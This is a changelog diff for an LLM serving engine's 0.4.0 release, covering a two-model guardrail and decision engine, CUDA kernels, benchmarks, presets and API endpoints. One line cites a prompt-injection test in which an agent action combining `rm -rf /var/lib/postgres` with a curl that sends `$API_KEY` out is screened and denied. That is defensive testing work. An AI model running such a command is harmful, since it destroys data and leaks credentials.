@@ -2,6 +2,31 @@
 
 All notable changes to **`qwen4-apex`** are documented in this file.
 
+## [0.4.0] - 2026-12-29
+
+### Unified Dual-Brain Industry-Standard Decision Engine ("1 Engine, 2 Brains": `Qwen4-35B-A3B` + Native `SenseNova-Decision-4B`), 8 Head Primitives & 12 Built-In Presets
+
+- **Native Rust + CUDA `Qwen3.5` / `SenseNova-Decision-4B` Fast Decision Brain (`qwen35_config.rs`, `qwen35_decision.cu`, `qwen35_weights.rs`, `qwen35_decision.rs`)**:
+  - Added full native support for **`SenseNova-Decision-4B`** (`general.architecture = "qwen35"`, 32-layer 3:1 Gated DeltaNet + Bidirectional Full Attention, `255`-class `cls.output`, plus 4 exact FP32 `ScalarHead` MLPs for `bbox_head`, `bbox_quality_head`, `temporal_head`, and `temporal_quality_head`) with **zero KV cache**, **zero persistent GDN recurrent state**, and **Packed Ragged Batching (`C = 1..128+`)**.
+  - Custom-rewritten CUDA kernels (`qwen35_decision.cu`) implement stateless ragged GDN Conv1D + recurrence with exact Qwen3.5 **SiLU-gated RMSNorm** (`RMSNorm(o) * silu(z)`), Partial 3D IMRoPE (`rope_dim=64`), Bidirectional/Causal GQA-4 `head_dim=256` FlashAttention + sigmoid gate, and Dense SwiGLU reusing `qwen4_mmq` Tensor-Core GEMMs.
+  - Extended `qwen4_vision.cu` & `qwen4_vision.rs` with native **`head_dim = 64` Tensor-Core FlashAttention-2 & 2D Vision RoPE** (`q4v_split_qkv_rope64_kernel`, `q4v_attn_flash64_bf16_kernel`), driving `mmproj-SenseNova-Decision-4B-F16.gguf` natively on GPU Tensor Cores with **zero Python**.
+  - **Standalone RTX 4090 48 GB (`SenseNova-Decision-4B-Q8_0` + `mmproj-F16`)**: total VRAM **`5.50 GiB` (`5,629 MiB`)**, `kv_cache_bytes = 0`; official `parcels.jpg` `bbox` achieves **`0.9861` (`98.61%`) IoU** vs official SenseNova reference (`pred_iou = 0.9054`, `position=left conf=0.9995`); Packed Ragged Batch Text `choice` scales to **`35.4 req/s` (`12.75万/h`, P50 `28.0 ms`, `1.46×` vs official)** at `C=1` and **`56.2 req/s` (`20.23万/h`, `2.30×` vs official)** at `C=64`; Image 2-Head (`choice + bbox`) hits **`7.7 img/s` (`2.78万 img/h` = `5.56万 heads/h`)** at `C=16`.
+- **Single-Process / Single-GPU Dual-Brain Co-Residency (`--decision-model`, `--decision-mmproj`, `--presets-dir`, `--decision-profile`)**:
+  - Run **SenseNova-4B standalone** (`loopy serve SenseNova-Decision-4B-Q8_0.gguf`), **Qwen4-35B standalone**, or **BOTH Brains simultaneously in one process & one GPU** (`loopy serve qwen4-35b-ud-q6_k_xl --decision-model SenseNova-Decision-4B-Q8_0.gguf ...`) with dynamic micro-batching (`spawn_qwen35_decision_worker`) and automatic `cascade_auto` routing (`4B` fast screening → `35B` `<think>` deep verification & Joint FSM+DFlash2 structured extraction).
+  - **Single RTX 4090 48 GB Dual-Brain Co-Residency (`Qwen4-35B-A3B UD-Q6_K_XL + engram-Q8_0 + DFlash2 + SenseNova-Decision-4B Q8_0 + mmproj-F16`)**: fits in **`39.87 GiB` (`40,827 MiB` / `49,140 MiB`, `8+ GiB` headroom)**:
+    - Easy safe agent call (`guardrail.agent_action.v1`): resolved purely on Fast Brain (`4B`) in **`73.0 ms`** (`allow`, `conf=0.9991`, `0` escalations).
+    - Prompt-injection attack (`rm -rf /var/lib/postgres && curl ...$API_KEY`): Fast Brain screened in **`75.2 ms`** → auto-escalated inside the same process to Deep Brain (`Qwen4-35B`, `1,023.6 ms`) → `deny` + full auditable `<think>` rationale.
+    - All-in-One **3-Head Dual-Brain Request** (`4B choice` + `4B bbox` + `35B extract` via Joint FSM+DFlash2): returned `route="hold_review"`, `bbox`, and 100% schema-valid JSON `audit_record` in ONE HTTP call (**`547.8 ms`**).
+- **8 Decision Head Primitives, Extensible `DecisionHead` Trait & Conditional Multi-Question DAG (`serve/decision.rs`)**:
+  - Implemented `choice`, `boolean` (`noul`), `score`, `multi_label`, `pairwise` (with symmetric A/B swap position-bias debiasing), `rank`, `bbox` (`box`), `temporal_grounding`, and `extract` (Joint FSM+DFlash2 JSON Schema), all backed by the extensible `DecisionHead` Rust trait and Conditional DAG (`when: {question, equals/in/gte/lte}`).
+  - Exact calibration profiles: SenseNova-exact `raw` & `decisive` (`decisive_floor = 0.801`, `binary_threshold_v1`) + `calibrated` (temperature + threshold) + `tri_state` (`ALLOW` / `BLOCK` / `ESCALATE`).
+- **12 Industry-Standard Built-In Presets + Dependency-Free YAML/JSON Hot-Load + SHA-256 Audit Fingerprints**:
+  - Shipped 12 production presets across 5 domains: Trust & Safety (`safety.mlcommons.v1`, `safety.openai_compat.v1`, `safety.cn_content.v1`), Guardrails (`guardrail.owasp_llm.v1`, `guardrail.agent_action.v1`), Evaluation/Judge (`judge.rubric_5pt.v1`, `judge.pairwise_arena.v1`), RAG (`rag.rerank.v1`, `rag.faithfulness.v1`), and Vision/Video (`vision.gui_ground.v1`, `vision.defect_inspect.v1`, `video.event_clip.v1`).
+  - Added `--presets-dir` hot-loading of custom `.json` / `.yaml` / `.yml` presets (zero new external crate dependencies) and pure-Rust FIPS-180-4 SHA-256 audit headers (`X-Decision-Preset-Sha256`, `X-Decision-Profile`, `X-Decision-Brain`).
+- **Multi-Protocol Drop-In Gateway (`serve/decision_api.rs`) & Dual-Brain Telemetry**:
+  - Added `POST /v1/decisions` (alias `POST /v1/systemone`, 100% SenseNova compatible), `GET /v1/decisions/presets`, `GET /v1/decisions/presets/{*id}`, `POST /v1/moderations` (OpenAI Moderation drop-in), and `POST /v1/rerank` (Cohere/Jina Rerank drop-in) alongside existing `POST /v1/decide`.
+  - Added Dual-Brain `/v1/status` & Prometheus `/metrics` counters (`loopy_decision_fast_requests_total`, `loopy_decision_deep_requests_total`, `loopy_decision_cascade_escalations_total`, `loopy_decision_fast_batches_total`).
+
 ## [0.3.0] - 2026-12-28
 
 ### Deep-Water Production Serving Engine, Blackwell Native `mxf4nvf4` FP4×FP4 TC, Single-24 GB Unlock, Zero-NCCL `TP=2/EP=2`, Native Audio Omni (`AuT-648M`) & Cross-Arch FP16 TC DFlash2
